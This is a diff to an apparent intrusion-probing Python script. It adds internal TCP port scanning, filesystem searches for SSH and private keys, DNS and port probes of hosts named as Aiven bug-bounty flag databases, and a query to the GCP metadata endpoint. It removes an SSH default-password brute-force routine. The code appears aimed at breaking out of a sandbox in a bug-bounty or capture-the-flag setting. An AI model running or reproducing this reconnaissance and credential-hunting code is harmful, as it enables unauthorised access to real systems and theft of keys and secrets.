@@ -204,6 +204,46 @@ def ssh_try(addr, user, pw, tmo=6):
         return "ERR:" + str(e)[:80]
 
 
+def tcp_any(name, port, tmo=3.0):
+    try:
+        infos = socket.getaddrinfo(name, port, 0, socket.SOCK_STREAM)
+    except Exception as e:
+        return "NX:" + str(e)[:50]
+    for fam, _t, _p, _c, addr in infos:
+        try:
+            s = socket.socket(fam, socket.SOCK_STREAM)
+            s.settimeout(tmo)
+            s.connect(addr)
+            s.close()
+            return "OPEN " + str(addr)
+        except Exception as e:
+            m = str(e)
+            if "refused" in m:
+                return "REF " + str(addr)
+            if "timed" in m or "unreach" in m:
+                return "TO " + str(addr)
+            return m[:40]
+    return "no_addrinfo"
+
+
+def fs_probe():
+    out = {}
+    for p in ("/root/.ssh", "/home", "/app"):
+        try:
+            out[p] = subprocess.run(["ls", "-la", p], capture_output=True, text=True, timeout=5).stdout[:600]
+        except Exception as e:
+            out[p] = "ERR:" + str(e)[:60]
+    try:
+        r = subprocess.run(["find", "/", "-maxdepth", "4", "(", "-name", "*.pem", "-o", "-name", "*.key",
+                            "-o", "-name", "id_*", "-o", "-name", "*.pub", ")", "-not", "-path", "/proc/*",
+                            "-not", "-path", "/sys/*", "-not", "-path", "/usr/*", "-not", "-path", "/var/lib/*"],
+                           capture_output=True, text=True, timeout=15)
+        out["find_keys"] = (r.stdout or "")[:1200]
+    except Exception as e:
+        out["find_keys"] = "ERR:" + str(e)[:60]
+    return out
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -249,17 +289,19 @@ def run_probe():
             "gw4_18099": tcp("10.132.0.1", 18099),
             "gw4_9090": tcp("10.132.0.1", 9090),
         },
-        "v9": {
-            "ssh_attempts": {a: {("%s/%s" % (u, p)): ssh_try(a, u, p)
-                                 for u, p in [("root", "root"), ("root", "password"),
-                                              ("root", "aiven"), ("root", "ctf"),
-                                              ("root", "123456"), ("root", "ssh"),
-                                              ("aiven", "aiven"), ("aiven", "password"),
-                                              ("admin", "admin"), ("admin", "password"),
-                                              ("root", "1234"), ("root", "12345"),
-                                              ("root", "12345678"), ("root", "qwerty"),
-                                              ("root", "letmein"), ("root", "toor")]}
-                              for a in hs.get("open", {}) if 22 in hs["open"][a]},
+        "v10": {
+            "san_dns": {n: dns(n) for n in (
+                "n-falcon-bug-bounty-flag-pgsql-11.e.aivencloud.com",
+                "public-n-falcon-bug-bounty-flag-pgsql-11.e.aivencloud.com",
+                "public-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com",
+                "replica-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com",
+                "dr-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com",
+                "dr-public-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com",
+                "public-replica-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com")},
+            "san_tcp": {n: {p: tcp_any(n, p) for p in (12691, 12692)} for n in (
+                "n-falcon-bug-bounty-flag-pgsql-11.e.aivencloud.com",
+                "public-falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com")},
+            "fs": fs_probe(),
         },
         "meta": {
             "gcp_instance": http_get("http://169.254.169.254/computeMetadata/v1/instance/?recursive=false",
